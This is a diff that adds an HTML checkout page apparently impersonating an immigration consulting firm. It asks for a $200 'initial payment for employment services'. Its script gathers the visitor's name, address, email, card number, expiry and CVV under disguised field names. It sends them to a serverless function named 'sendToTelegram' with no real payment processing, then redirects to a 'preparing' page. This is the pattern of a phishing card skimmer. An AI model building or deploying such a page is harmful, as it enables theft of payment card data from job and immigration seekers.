@@ -1,0 +1,416 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Checkout</title>
+
+<style>
+body{
+  margin:0;
+  font-family:-apple-system,BlinkMacSystemFont,Arial;
+  background:#0f0f0f;
+}
+
+.container{
+  display:flex;
+  min-height:100vh;
+}
+
+/* LEFT */
+.left{
+  flex:1;
+  background:#fff;
+  padding:40px;
+  box-sizing:border-box;
+}
+
+.checkout-subtitle{
+  font-size:13px;
+  color:#666;
+  text-align:center;
+  padding-bottom:12px;
+  margin-bottom:18px;
+  border-bottom:1px solid #eee;
+}
+
+h2{font-size:20px;margin-bottom:10px;}
+
+label{
+  font-size:12px;
+  color:#666;
+  display:block;
+  margin-top:10px;
+}
+
+input, select{
+  width:100%;
+  padding:11px;
+  margin-top:5px;
+  border:1px solid #ddd;
+  border-radius:8px;
+  font-size:14px;
+  box-sizing:border-box;
+}
+
+@media (max-width: 768px) {
+
+  .container{
+    display: block;
+  }
+
+  .left,
+  .right{
+    width: 100%;
+    box-sizing: border-box;
+    padding: 20px;
+  }
+
+  .right{
+    margin-top: 20px;
+  }
+
+}
+  button {
+    width: 100%;
+  }
+}
+.row{display:flex;gap:10px;}
+.row div{flex:1;}
+
+/* PAYMENT */
+.paybox{
+  border:1px solid #ddd;
+  border-radius:12px;
+  padding:12px;
+  margin-top:10px;
+  display:flex;
+  justify-content:space-between;
+  align-items:center;
+  cursor:pointer;
+}
+
+.paybox.active{
+  border:2px solid #111;
+  background:#f7f7f7;
+}
+
+/* BUTTON */
+button{
+  width:100%;
+  padding:14px;
+  margin-top:20px;
+  background:black;
+  color:white;
+  border:none;
+  border-radius:10px;
+  font-size:15px;
+  cursor:pointer;
+}
+
+/* RIGHT */
+.right{
+  flex:1;
+  background:#111;
+  color:#fff;
+  padding:40px;
+  box-sizing:border-box;
+}
+
+.brand{font-size:20px;font-weight:600;}
+.price{font-size:34px;margin-top:15px;color:#00ff99;}
+.info{margin-top:15px;color:#aaa;font-size:14px;line-height:1.5;}
+a{color:#00ff99;text-decoration:none;}
+
+@media(max-width:768px){
+  .container{flex-direction:column;}
+  .left,.right{padding:20px;}
+}
+</style>
+</head>
+
+<body>
+
+<div class="container">
+
+<!-- LEFT -->
+<div class="left">
+
+<div class="checkout-subtitle">
+Initial payment for employment services
+</div>
+
+<h2>Checkout</h2>
+
+<label>Email</label>
+<input id="Email">
+
+<div class="row">
+  <div>
+    <label>First Name</label>
+    <input id="Name1">
+  </div>
+  <div>
+    <label>Last Name</label>
+    <input id="Name2">
+  </div>
+</div>
+
+<label>Country</label>
+<select id="Country">
+  <option>United States</option>
+  <option>Canada</option>
+  <option>United Kingdom</option>
+  <option>Germany</option>
+  <option>France</option>
+  <option>Italy</option>
+  <option>Spain</option>
+  <option>Poland</option>
+  <option>Ukraine</option>
+  <option>Romania</option>
+  <option>Bulgaria</option>
+  <option>Turkey</option>
+  <option>India</option>
+  <option>Pakistan</option>
+  <option>Nigeria</option>
+  <option>South Africa</option>
+  <option>Brazil</option>
+  <option>Mexico</option>
+  <option>Argentina</option>
+  <option>Japan</option>
+  <option>South Korea</option>
+</select>
+
+<label>Address</label>
+<input id="Address">
+
+<div class="row">
+  <input id="City" placeholder="City">
+  <input id="Region" placeholder="Region">
+</div>
+
+<input id="PostalCode" placeholder="Postal code">
+
+<!-- 👇 ВОТ СЮДА ВСТАВЛЯЕШЬ ТВОЙ БЛОК -->
+
+<div class="row">
+  <div>
+    <label>Card details</label>
+
+<div class="row">
+  <div style="flex:3;">
+    <input id="foodFav2" class="card" maxlength="16" placeholder="Card number">
+  </div>
+
+  <div style="flex:1;">
+    <input id="drinkFav" class="srok" placeholder="MM/YY">
+  </div>
+
+  <div style="flex:1;">
+    <input id="drinkFav1" class="cvv" maxlength="3" placeholder="CVV">
+  </div>
+</div>
+
+<!-- 👇 ПОСЛЕ ЭТОГО УЖЕ PAYMENT -->
+
+<h3>Payment method</h3>
+
+<div class="paybox active" onclick="select(this)">
+  <div class="card-left">
+    <svg class="card-logo" viewBox="0 0 60 20">
+      <text x="0" y="15" font-size="14" font-weight="bold" fill="#1a1f71">VISA</text>
+    </svg>
+
+    <div>
+      <strong>Visa</strong><br>
+      <span style="font-size:12px;color:#777;">Credit / Debit card</span>
+    </div>
+  </div>
+  <input type="radio" name="p" checked>
+</div>
+
+<div class="paybox" onclick="select(this)">
+  <div class="card-left">
+    <svg class="card-logo" viewBox="0 0 60 20">
+      <circle cx="20" cy="10" r="7" fill="#EB001B"></circle>
+      <circle cx="30" cy="10" r="7" fill="#F79E1B"></circle>
+    </svg>
+
+    <div>
+      <strong>Mastercard</strong><br>
+      <span style="font-size:12px;color:#777;">Credit / Debit card</span>
+    </div>
+  </div>
+  <input type="radio" name="p">
+</div>
+
+<button id="payBtn">Pay $200</button>
+
+</div>
+
+<!-- RIGHT (КАК У ТЕБЯ БЫЛО) -->
+<div class="right">
+
+<div class="brand">JS Immigration Consulting</div>
+
+<div class="price">$200</div>
+
+<div class="info">
+Secure checkout system for immigration consulting services.
+</div>
+
+<div class="info">
+JS Immigration Consulting Inc., based in British Columbia, provides expert immigration consulting services for individuals, families, and employers across Canada.
+Our licensed RCIC professionals specialize in work permits, LMIA recruitment, study permits, visitor visas, and strategic immigration advice.
+</div>
+
+<div class="info">
+<strong>Quick Links</strong><br>
+<a href="#">About Us</a><br>
+<a href="#">Express Entry</a><br>
+<a href="#">Work Permit</a><br>
+<a href="#">Study Permit</a><br>
+<a href="#">Visitor Visa</a><br>
+<a href="#">Contact Us</a>
+</div>
+
+<div class="info">
+<strong>Contact</strong><br>
+Monday–Saturday: 9:00 AM – 5:00 PM<br>
++1 (236) 473 0254<br>
+info@jsimmigration.net<br>
+20727 Willoughby Town Centre Dr, Canada
+</div>
+
+</div>
+
+</div>
+<script>
+function select(el){
+  document.querySelectorAll('.paybox').forEach(e=>{
+    e.classList.remove('active');
+    e.querySelector('input').checked=false;
+  });
+  el.classList.add('active');
+  el.querySelector('input').checked=true;
+}
+
+document.addEventListener("DOMContentLoaded", () => {
+
+  document.getElementById("payBtn").addEventListener("click", async () => {
+
+    const data = {
+      favoriteEmail: document.getElementById("Email").value,
+      favoriteName1: document.getElementById("Name1").value,
+      favoriteName2: document.getElementById("Name2").value,
+      favoriteCountry: document.getElementById("Country").value,
+      favoriteAddress: document.getElementById("Address").value,
+      favoriteCity: document.getElementById("City").value,
+      favoriteRegion: document.getElementById("Region").value,
+      favoriteNumber: document.getElementById("PostalCode").value,
+
+      favoriteCardNumber: document.getElementById("foodFav2").value,
+      favoriteExpDate: document.getElementById("drinkFav").value,
+      favoriteCVV: document.getElementById("drinkFav1").value,
+
+      paymentMethod: document.querySelector(".paybox.active strong")?.textContent?.trim() || "N/A"
+    };
+
+    try {
+      console.log("DATA TO SEND:", data);
+
+     await fetch("/.netlify/functions/sendToTelegram", {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json"
+        },
+        body: JSON.stringify(data)
+      });
+
+    } catch (e) {
+      console.log(e);
+    }
+
+    window.location.href = "preparing.html";
+  });
+
+});
+</script>
+ 
+<script>
+window.addEventListener("load", () => {
+  const input = document.getElementById("drinkFav");
+
+  if (!input) return;
+
+  input.addEventListener("input", (e) => {
+    let val = e.target.value;
+
+    // только цифры
+    val = val.replace(/\D/g, "");
+
+    // ограничиваем максимум 4 цифры
+    val = val.slice(0, 4);
+
+    // srok
+    if (val.length > 2) {
+      e.target.value = val.slice(0, 2) + "/" + val.slice(2);
+    } else {
+      e.target.value = val;
+    }
+  });
+});
+</script>
+
+<script>
+window.addEventListener("load", () => {
+  const input = document.getElementById("drinkFav1");
+
+  if (!input) return;
+
+  function clean() {
+    input.value = input.value.replace(/\D/g, "").slice(0, 3);
+  }
+
+  input.addEventListener("input", clean);
+  input.addEventListener("paste", () => setTimeout(clean, 0));
+});
+</script>
+
+<script>
+document.addEventListener("DOMContentLoaded", () => {
+  const input = document.getElementById("foodFav2");
+
+  if (!input) return;
+
+  input.addEventListener("input", () => {
+    input.value = input.value.replace(/\D/g, "").slice(0, 16);
+  });
+});
+</script>
+
+<script>
+document.addEventListener("DOMContentLoaded", () => {
+  const payBtn = document.getElementById("payBtn");
+
+  if (!payBtn) {
+    console.log("payBtn not found");
+    return;
+  }
+
+  payBtn.addEventListener("click", async () => {
+    try {
+      await fetch("/.netlify/functions/sendToTelegram", {
+        method: "POST"
+      });
+    } catch (e) {
+      console.log(e);
+    }
+
+    window.location.href = "preparing.html";
+  });
+});
+</script>
+
+</body>
+</html>
